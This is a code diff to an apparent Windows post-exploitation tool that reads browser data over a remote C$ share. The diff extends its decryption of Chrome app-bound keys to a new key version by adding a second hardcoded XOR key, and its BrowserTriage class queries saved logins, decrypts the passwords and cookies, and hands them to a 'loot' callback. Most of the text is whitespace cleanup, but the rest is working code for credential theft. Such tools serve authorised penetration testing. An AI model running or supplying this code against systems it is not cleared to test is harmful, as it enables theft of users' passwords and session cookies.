@@ -25,7 +25,7 @@ class APP_BOUND_KEY(Structure):
         super().__init__(data, alignment)
 
         self.key = None
-    
+
     structure = (
         ("PathLength", "<L=0"),
         ("_Path", "_-Path", 'self["PathLength"]'),
@@ -48,10 +48,13 @@ class APP_BOUND_KEY(Structure):
         else: # from https://github.com/runassu/chrome_v20_decryption/blob/main/decrypt_chrome_v20_cookie.py
             aes_key = bytes.fromhex("B31C6E241AC846728DA9C1FAC4936651CFFB944D143AB816276BCC6DA0284787")
             chacha20_key = bytes.fromhex("E98F37D7F4E1FA433D19304DC2258042090E2D1D7EEA7670D41F738D08729660")
-            xor_key = bytes.fromhex("CCF8A1CEC56605B8517552BA1A2D061C03A29E90274FB2FCF59BA4B75C392390")
-            
+            xor_keys = {
+                3: bytes.fromhex("CCF8A1CEC56605B8517552BA1A2D061C03A29E90274FB2FCF59BA4B75C392390"),
+                4: bytes.fromhex("208A6DA7114A44E6B463114BD9DA397E939ADEFEDBF4588117926B0F2C503158")
+            }
+
             flag = self["Key"][0]
-            
+
             if flag == 1 or flag == 2:
                 iv = self["Key"][1:13]
                 encrypted_text = self["Key"][13:45]
@@ -59,20 +62,20 @@ class APP_BOUND_KEY(Structure):
                     cipher = AES.new(aes_key, AES.MODE_GCM, nonce=iv)
                 elif flag == 2:
                     cipher = ChaCha20_Poly1305.new(key=chacha20_key, nonce=iv)
-            elif flag == 3 and cng_chromekey is not None:
+            elif flag in [3,4] and cng_chromekey is not None:
                 # Prepare the chromekey
                 cng_chromekey = CHROME_KEY_DATA_BLOB(cng_chromekey)["Key"]
 
                 encrypted_aes_key = self["Key"][1:33]
                 iv = self["Key"][33:45]
                 encrypted_text = self["Key"][45:77]
-                                
+
                 cipher = AES.new(cng_chromekey, AES.MODE_CBC, b"\x00" * 16)
                 intermediate_key = cipher.decrypt(ciphertext=encrypted_aes_key)
-                xored_intermediate_key = byte_xor(intermediate_key, xor_key)
+                xored_intermediate_key = byte_xor(intermediate_key, xor_keys[flag])
                 cipher = AES.new(xored_intermediate_key, AES.MODE_GCM, nonce=iv)
             else:
-                if flag not in [1,2,3]:
+                if flag not in [1,2,3,4]:
                     raise ValueError(f"Unsupported flag: {flag}. Oops, Chrome did it again!")
                 return None
             self.key = cipher.decrypt(ciphertext=encrypted_text)
@@ -80,7 +83,7 @@ class APP_BOUND_KEY(Structure):
 
 class AppBoundKey:
     def __init__(self, dpapi_blob: bytes):
-        self.dpapi_blob = dpapi_blob[4:] 
+        self.dpapi_blob = dpapi_blob[4:]
         self.app_bound_key = None
 
     @property
@@ -319,7 +322,7 @@ class BrowserTriage(Triage):
     }
 
     share = "C$"
-    
+
     def __init__(
         self,
         target: Target,
@@ -329,13 +332,13 @@ class BrowserTriage(Triage):
         false_positive: List[str] | None = None,
     ) -> None:
         super().__init__(
-            target, 
-            conn, 
-            masterkeys=masterkeys, 
-            per_loot_callback=per_secret_callback, 
+            target,
+            conn,
+            masterkeys=masterkeys,
+            per_loot_callback=per_secret_callback,
             false_positive=false_positive
         )
-            
+
     def triage_browsers(
         self, gather_cookies: bool = False, bypass_shared_violation: bool = False, cng_chromekey: bytes = None
     ) -> Tuple[List[LoginData], List[Cookie]]:
@@ -448,7 +451,7 @@ class BrowserTriage(Triage):
                             continue
                         yandex_key = decrypted_data[len(yandex_signature):len(yandex_signature) + 32]
                         logging.debug(f"Yandex browser local_encryptor_data key retrieved: {yandex_key}")
-                    
+
                     query = cursor.execute(
                         "SELECT origin_url, username_value, password_value, username_element, password_element, signon_realm FROM logins"
                     )
@@ -457,9 +460,9 @@ class BrowserTriage(Triage):
                         for url, username, encrypted_password, username_element, password_element, signon_realm in lines:
                             if encrypted_password == b"":
                                 continue
-                            
+
                             if browser == "yandex":
-                                header = hashlib.sha1(( url + 
+                                header = hashlib.sha1(( url +
                                         "\x00" + username_element +
                                         "\x00" + username +
                                         "\x00" + password_element +
@@ -476,7 +479,7 @@ class BrowserTriage(Triage):
                                 username=username,
                                 encrypted_password=encrypted_password,
                             )
-                            
+
                             if login_data.decrypt(aeskey=aeskey if yandex_key is None else yandex_key, app_bound_key=app_bound_key, header=header):
                                 credentials.append(login_data)
                                 if self.per_loot_callback is not None:
